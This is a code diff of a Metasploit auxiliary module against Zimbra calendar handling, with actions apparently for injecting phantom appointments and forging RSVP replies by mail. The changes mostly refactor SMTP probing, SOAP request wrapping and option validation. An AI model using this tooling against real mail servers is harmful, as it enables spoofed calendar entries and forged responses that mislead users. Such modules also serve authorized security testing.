@@ -21,19 +21,6 @@ class MetasploitModule < Msf::Auxiliary
   # RFC 5545 INTEGER and Zimbra DurationInfo use signed 32-bit values.
   MAX_ICAL_INTEGER = 2_147_483_647
 
-  # Zimbra uses a reserved folder ID for Trash, independent of the localized folder name.
-  # https://github.com/Zimbra/zm-mailbox/blob/develop/common/src/java/com/zimbra/common/mailbox/FolderConstants.java
-  TRASH_FOLDER_ID = '3'
-
-  # GetAppointmentResponse uses IcalXmlStrMap's abbreviated SOAP participation states.
-  # https://github.com/Zimbra/zm-mailbox/blob/develop/store/src/java/com/zimbra/cs/mailbox/calendar/IcalXmlStrMap.java
-  PARTSTAT_CODES = {
-    'ACCEPTED' => 'AC',
-    'DECLINED' => 'DE',
-    'TENTATIVE' => 'TE',
-    'NEEDS-ACTION' => 'NE'
-  }.freeze
-
   def initialize(info = {})
     super(
       update_info(
@@ -113,6 +100,9 @@ class MetasploitModule < Msf::Auxiliary
         OptInt.new('VERIFY_TIMEOUT', [true, 'Seconds to wait for the verified Calendar result', 30])
       ]
     )
+    # SMTPDeliver registers RHOST separately, but inline console targets use RHOSTS.
+    deregister_options('RHOSTS', 'RHOST')
+    register_options([Opt::RHOSTS(nil, true, 'The single Zimbra server for mail delivery and optional verification')])
   end
 
   def validate
@@ -128,9 +118,15 @@ class MetasploitModule < Msf::Auxiliary
     reason = option_error
     return Msf::Exploit::CheckCode::Unknown(reason) if reason
 
-    smtp = probe_smtp
-    return check_code_for_smtp(smtp) unless smtp[:status] == :success
-    return Msf::Exploit::CheckCode::Unknown('SMTP is reachable, but Zimbra and the vulnerability were not identified') unless verification_configured?
+    smtp = zimbra_smtp_probe
+    return Msf::Exploit::CheckCode::Unknown(smtp[:reason]) unless smtp[:status] == :success
+
+    unless verification_configured?
+      return Msf::Exploit::CheckCode::Unknown(
+        'SMTP is reachable. Set VERIFY_USERNAME and VERIFY_PASSWORD for the MAILTO mailbox ' \
+        'to identify Zimbra and check the prerequisites for this action.'
+      )
+    end
 
     context = action_context
     verification = prepare_verification(context)
@@ -172,13 +168,13 @@ class MetasploitModule < Msf::Auxiliary
     report_action_vulnerability(context, proof[:reason], service)
   end
 
-  def send_request_cgi(options = {}, timeout = 20, *_unused)
+  def zimbra_soap_http_request(options, timeout = nil)
     # SMTPDeliver owns connect/disconnect; SOAP needs a separate HTTP client.
     options = options.merge('rport' => datastore['WEB_PORT'], 'SSL' => datastore['WEB_SSL'])
     http_client = zimbra_calendar_http_client(options)
-    super(options.merge('client' => http_client), timeout, false)
+    send_request_cgi(options.merge('client' => http_client), timeout || 20, false)
   ensure
-    Msf::Exploit::Remote::HttpClient.instance_method(:disconnect).bind_call(self, http_client) if http_client
+    zimbra_http_disconnect(http_client) if http_client
   end
 
   private
@@ -257,7 +253,7 @@ class MetasploitModule < Msf::Auxiliary
       return reason if reason
       return "#{name} must be a bare email address" if value.match?(/[<>"(),;:\\]/)
     end
-    if %w[MAILFROM MAILTO].include?(name) && (!value.ascii_only? || value != datastore[name])
+    if %w[MAILFROM MAILTO].include?(name) && !datastore[name].ascii_only?
       return "#{name} must be an ASCII SMTP address"
     end
     return "#{name} must contain at most #{maximum} bytes" if maximum && value.bytesize > maximum
@@ -282,14 +278,18 @@ class MetasploitModule < Msf::Auxiliary
                datastore['ICAL_METHOD']
              end
 
+    recipient = zimbra_xml_string(datastore['MAILTO'])
+    uid = zimbra_xml_string(datastore['UID'])
+    uid = SecureRandom.uuid if action.name == 'PHANTOM_INJECT' && uid.blank?
+
     {
       action: action.name,
       method: method,
-      uid: action.name == 'PHANTOM_INJECT' ? zimbra_xml_string(datastore['UID']).presence || SecureRandom.uuid : zimbra_xml_string(datastore['UID']),
-      recipient: zimbra_xml_string(datastore['MAILTO']),
+      uid: uid,
+      recipient: recipient,
       sender: zimbra_xml_string(datastore['MAILFROM']),
       organizer: zimbra_xml_string(datastore['ORGANIZER']),
-      attendee: zimbra_xml_string(action.name == 'RSVP_FORGE' ? datastore['ATTENDEE'] : datastore['MAILTO']),
+      attendee: action.name == 'RSVP_FORGE' ? zimbra_xml_string(datastore['ATTENDEE']) : recipient,
       subject: zimbra_xml_string(datastore['SUBJECT']),
       location: zimbra_xml_string(datastore['LOCATION'].to_s),
       description: zimbra_xml_string(datastore['DESCRIPTION'].to_s),
@@ -366,25 +366,6 @@ class MetasploitModule < Msf::Auxiliary
 
   def smtp_status(response)
     response.strip.gsub(/[\r\n]+/, ' ')
-  end
-
-  def probe_smtp
-    connect
-    smtp_banner = banner.to_s
-    return { status: :unexpected, reason: 'No SMTP banner was received' } if smtp_banner.empty?
-    return { status: :not_smtp, reason: 'The service did not return an SMTP 220 banner' } unless smtp_banner.start_with?('220')
-
-    { status: :success }
-  rescue Rex::ConnectionError => e
-    { status: :unreachable, reason: e.message }
-  ensure
-    zimbra_smtp_close
-  end
-
-  def check_code_for_smtp(result)
-    return Msf::Exploit::CheckCode::Safe(result[:reason]) if result[:status] == :not_smtp
-
-    Msf::Exploit::CheckCode::Unknown(result[:reason])
   end
 
   def verification_partial?
